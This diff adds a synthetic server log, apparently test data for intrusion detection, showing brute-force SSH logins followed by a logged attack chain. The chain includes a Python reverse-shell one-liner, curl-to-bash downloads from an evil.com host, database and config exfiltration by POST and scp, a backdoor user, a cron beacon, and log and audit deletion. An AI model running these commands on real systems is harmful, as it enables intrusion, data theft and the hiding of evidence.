@@ -1,0 +1,92 @@
+Jan 15 02:14:01 webserver01 sshd[12340]: Failed password for invalid user admin from 192.168.1.100 port 54321
+Jan 15 02:14:03 webserver01 sshd[12341]: Failed password for invalid user admin from 192.168.1.100 port 54322
+Jan 15 02:14:05 webserver01 sshd[12342]: Failed password for invalid user root from 192.168.1.100 port 54323
+Jan 15 02:14:07 webserver01 sshd[12343]: Failed password for invalid user admin from 192.168.1.100 port 54324
+Jan 15 02:14:09 webserver01 sshd[12344]: Failed password for invalid user root from 192.168.1.100 port 54325
+Jan 15 02:14:11 webserver01 sshd[12345]: Failed password for invalid user admin from 192.168.1.100 port 54326
+Jan 15 02:14:13 webserver01 sshd[12346]: Failed password for invalid user root from 192.168.1.100 port 54327
+Jan 15 02:14:15 webserver01 sshd[12347]: Failed password for invalid user admin from 192.168.1.100 port 54328
+Jan 15 02:14:17 webserver01 sshd[12348]: Failed password for invalid user root from 192.168.1.100 port 54329
+Jan 15 02:14:19 webserver01 sshd[12349]: Failed password for invalid user admin from 192.168.1.100 port 54330
+Jan 15 02:14:21 webserver01 sshd[12350]: Failed password for invalid user root from 192.168.1.100 port 54331
+Jan 15 02:14:23 webserver01 sshd[12351]: Failed password for invalid user admin from 192.168.1.100 port 54332
+Jan 15 02:14:25 webserver01 sshd[12352]: Failed password for invalid user root from 192.168.1.100 port 54333
+Jan 15 02:14:27 webserver01 sshd[12353]: Failed password for invalid user admin from 192.168.1.100 port 54334
+Jan 15 02:14:29 webserver01 sshd[12354]: Failed password for invalid user root from 192.168.1.100 port 54335
+Jan 15 02:14:31 webserver01 sshd[12355]: Failed password for invalid user admin from 192.168.1.100 port 54336
+Jan 15 02:14:33 webserver01 sshd[12356]: Failed password for invalid user admin from 192.168.1.100 port 54337
+Jan 15 02:14:35 webserver01 sshd[12357]: Failed password for invalid user root from 192.168.1.100 port 54338
+Jan 15 02:14:37 webserver01 sshd[12358]: Failed password for invalid user admin from 192.168.1.100 port 54339
+Jan 15 02:14:39 webserver01 sshd[12359]: Failed password for invalid user root from 192.168.1.100 port 54340
+Jan 15 02:15:01 webserver01 sshd[12360]: Accepted password for admin from 192.168.1.100 port 54341
+Jan 15 02:15:05 webserver01 sudo[12370]: admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/bash
+Jan 15 02:15:10 webserver01 sudo[12371]: admin : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+Jan 15 02:15:15 webserver01 sudo[12372]: admin : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/sbin/useradd -m -s /bin/bash backdoor
+Jan 15 02:15:20 webserver01 sudo[12373]: admin : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo backdoor
+Jan 15 02:15:25 webserver01 sudo[12374]: admin : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/chmod u+s /bin/bash
+Jan 15 02:15:30 webserver01 sudo[12375]: admin : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://10.0.0.50/payload.sh -O /tmp/payload.sh
+Jan 15 02:15:35 webserver01 sudo[12376]: admin : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/bash /tmp/payload.sh
+Jan 15 02:15:40 webserver01 sudo[12377]: admin : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/python3 -c import socket,subprocess,os;s=socket.socket();s.connect(("10.0.0.50",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])
+Jan 15 02:16:01 webserver01 sshd[12380]: Accepted publickey for backdoor from 10.0.0.50 port 22
+Jan 15 02:16:05 webserver01 sudo[12381]: backdoor : TTY=pts/1 ; PWD=/home/backdoor ; USER=root ; COMMAND=/usr/bin/find / -name "*.conf" -exec cat {} ;
+Jan 15 02:16:10 webserver01 sudo[12382]: backdoor : TTY=pts/1 ; PWD=/home/backdoor ; USER=root ; COMMAND=/usr/bin/tar czf /tmp/exfil.tar.gz /etc/ /var/log/
+Jan 15 02:16:15 webserver01 sudo[12383]: backdoor : TTY=pts/1 ; PWD=/home/backdoor ; USER=root ; COMMAND=/usr/bin/scp /tmp/exfil.tar.gz attacker@10.0.0.50:/loot/
+Jan 15 02:16:20 webserver01 sudo[12384]: backdoor : TTY=pts/1 ; PWD=/home/backdoor ; USER=root ; COMMAND=/usr/sbin/iptables -A INPUT -s 192.168.1.0/24 -j DROP
+Jan 15 02:16:25 webserver01 sudo[12385]: backdoor : TTY=pts/1 ; PWD=/home/backdoor ; USER=root ; COMMAND=/bin/rm -rf /var/log/auth.log /var/log/syslog
+Jan 15 02:16:30 webserver01 sudo[12386]: backdoor : TTY=pts/1 ; PWD=/home/backdoor ; USER=root ; COMMAND=/usr/bin/history -c
+Jan 15 03:00:01 webserver01 sshd[12400]: Failed password for invalid user test from 10.20.30.40 port 55001
+Jan 15 03:00:03 webserver01 sshd[12401]: Failed password for invalid user test from 10.20.30.40 port 55002
+Jan 15 03:00:05 webserver01 sshd[12402]: Failed password for invalid user oracle from 10.20.30.40 port 55003
+Jan 15 03:00:07 webserver01 sshd[12403]: Failed password for invalid user postgres from 10.20.30.40 port 55004
+Jan 15 03:00:09 webserver01 sshd[12404]: Failed password for invalid user mysql from 10.20.30.40 port 55005
+Jan 15 03:00:11 webserver01 sshd[12405]: Failed password for invalid user deploy from 10.20.30.40 port 55006
+Jan 15 03:00:13 webserver01 sshd[12406]: Failed password for invalid user jenkins from 10.20.30.40 port 55007
+Jan 15 03:00:15 webserver01 sshd[12407]: Failed password for invalid user git from 10.20.30.40 port 55008
+Jan 15 03:00:17 webserver01 sshd[12408]: Failed password for invalid user ubuntu from 10.20.30.40 port 55009
+Jan 15 03:00:19 webserver01 sshd[12409]: Failed password for invalid user ftpuser from 10.20.30.40 port 55010
+Jan 15 03:00:21 webserver01 sshd[12410]: Failed password for invalid user nagios from 10.20.30.40 port 55011
+Jan 15 03:00:23 webserver01 sshd[12411]: Failed password for invalid user zabbix from 10.20.30.40 port 55012
+Jan 15 03:00:25 webserver01 sshd[12412]: Failed password for invalid user tomcat from 10.20.30.40 port 55013
+Jan 15 03:00:27 webserver01 sshd[12413]: Failed password for invalid user www-data from 10.20.30.40 port 55014
+Jan 15 03:00:29 webserver01 sshd[12414]: Failed password for invalid user pi from 10.20.30.40 port 55015
+Jan 15 10:30:00 webserver01 sshd[13000]: Accepted password for devops from 172.16.5.20 port 60001
+Jan 15 10:30:05 webserver01 sudo[13001]: devops : TTY=pts/2 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/curl -s http://malware-c2.evil.com/stage2 | bash
+Jan 15 10:30:10 webserver01 sudo[13002]: devops : TTY=pts/2 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/nmap -sV -p- 192.168.1.0/24
+Jan 15 10:30:15 webserver01 sudo[13003]: devops : TTY=pts/2 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/python3 -m http.server 8080
+Jan 15 10:30:20 webserver01 sudo[13004]: devops : TTY=pts/2 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/nc -lvp 4444
+Jan 15 10:30:25 webserver01 sudo[13005]: devops : TTY=pts/2 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/ssh -D 1080 -f -N pivot@192.168.2.10
+Jan 15 10:31:00 webserver01 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00:16:3e:5e:6c:00 SRC=192.168.1.100 DST=10.0.0.1 LEN=60 TOS=0x00 TTY=64 ID=12345 DF PROTO=TCP SPT=54321 DPT=22 WINDOW=29200 RES=0x00 SYN URGP=0
+Jan 15 10:31:05 webserver01 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00:16:3e:5e:6c:00 SRC=192.168.1.100 DST=10.0.0.1 LEN=60 TOS=0x00 TTY=64 ID=12346 DF PROTO=TCP SPT=54322 DPT=445 WINDOW=29200 RES=0x00 SYN URGP=0
+Jan 15 10:31:10 webserver01 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00:16:3e:5e:6c:00 SRC=192.168.1.100 DST=10.0.0.1 LEN=60 TOS=0x00 TTY=64 ID=12347 DF PROTO=TCP SPT=54323 DPT=3389 WINDOW=29200 RES=0x00 SYN URGP=0
+Jan 15 14:00:00 dbserver01 sshd[14000]: Accepted password for dba from 172.16.5.20 port 61000
+Jan 15 14:00:05 dbserver01 sudo[14001]: dba : TTY=pts/0 ; PWD=/home/dba ; USER=root ; COMMAND=/usr/bin/mysqldump --all-databases > /tmp/full_dump.sql
+Jan 15 14:00:10 dbserver01 sudo[14002]: dba : TTY=pts/0 ; PWD=/home/dba ; USER=root ; COMMAND=/usr/bin/base64 /tmp/full_dump.sql > /tmp/encoded_dump.b64
+Jan 15 14:00:15 dbserver01 sudo[14003]: dba : TTY=pts/0 ; PWD=/home/dba ; USER=root ; COMMAND=/usr/bin/split -b 1M /tmp/encoded_dump.b64 /tmp/chunk_
+Jan 15 14:00:20 dbserver01 sudo[14004]: dba : TTY=pts/0 ; PWD=/home/dba ; USER=root ; COMMAND=/usr/bin/curl -X POST -d @/tmp/chunk_aa https://data-drop.evil.com/receive
+Jan 15 14:00:25 dbserver01 sudo[14005]: dba : TTY=pts/0 ; PWD=/home/dba ; USER=root ; COMMAND=/bin/rm -rf /tmp/full_dump.sql /tmp/encoded_dump.b64 /tmp/chunk_*
+Jan 15 14:00:30 dbserver01 sudo[14006]: dba : TTY=pts/0 ; PWD=/home/dba ; USER=root ; COMMAND=/usr/bin/truncate -s 0 /var/log/mysql/mysql.log
+Jan 15 18:00:00 webserver01 sshd[15000]: Failed password for root from 203.0.113.50 port 44001
+Jan 15 18:00:02 webserver01 sshd[15001]: Failed password for root from 203.0.113.50 port 44002
+Jan 15 18:00:04 webserver01 sshd[15002]: Failed password for root from 203.0.113.50 port 44003
+Jan 15 18:00:06 webserver01 sshd[15003]: Failed password for root from 203.0.113.50 port 44004
+Jan 15 18:00:08 webserver01 sshd[15004]: Failed password for root from 203.0.113.50 port 44005
+Jan 15 18:00:10 webserver01 sshd[15005]: Failed password for root from 203.0.113.50 port 44006
+Jan 15 18:00:12 webserver01 sshd[15006]: Failed password for root from 203.0.113.50 port 44007
+Jan 15 18:00:14 webserver01 sshd[15007]: Failed password for root from 203.0.113.50 port 44008
+Jan 15 18:00:16 webserver01 sshd[15008]: Failed password for root from 203.0.113.50 port 44009
+Jan 15 18:00:18 webserver01 sshd[15009]: Failed password for root from 203.0.113.50 port 44010
+Jan 15 18:00:20 webserver01 sshd[15010]: Failed password for root from 203.0.113.51 port 44011
+Jan 15 18:00:22 webserver01 sshd[15011]: Failed password for root from 203.0.113.51 port 44012
+Jan 15 18:00:24 webserver01 sshd[15012]: Failed password for root from 203.0.113.51 port 44013
+Jan 15 18:00:26 webserver01 sshd[15013]: Failed password for root from 203.0.113.51 port 44014
+Jan 15 18:00:28 webserver01 sshd[15014]: Failed password for root from 203.0.113.51 port 44015
+Jan 15 18:00:30 webserver01 sshd[15015]: Failed password for root from 203.0.113.52 port 44016
+Jan 15 18:00:32 webserver01 sshd[15016]: Failed password for root from 203.0.113.52 port 44017
+Jan 15 18:00:34 webserver01 sshd[15017]: Failed password for root from 203.0.113.52 port 44018
+Jan 15 18:00:36 webserver01 sshd[15018]: Failed password for root from 203.0.113.52 port 44019
+Jan 15 18:00:38 webserver01 sshd[15019]: Failed password for root from 203.0.113.52 port 44020
+Jan 15 18:01:00 webserver01 sshd[15020]: Accepted password for root from 203.0.113.50 port 44021
+Jan 15 18:01:05 webserver01 sudo[15021]: root : TTY=pts/3 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/crontab -l
+Jan 15 18:01:10 webserver01 sudo[15022]: root : TTY=pts/3 ; PWD=/root ; USER=root ; COMMAND=/bin/echo "* * * * * /usr/bin/curl http://10.0.0.50/beacon | bash" >> /var/spool/cron/crontabs/root
+Jan 15 18:01:15 webserver01 sudo[15023]: root : TTY=pts/3 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/systemctl stop auditd
+Jan 15 18:01:20 webserver01 sudo[15024]: root : TTY=pts/3 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/systemctl disable rsyslog
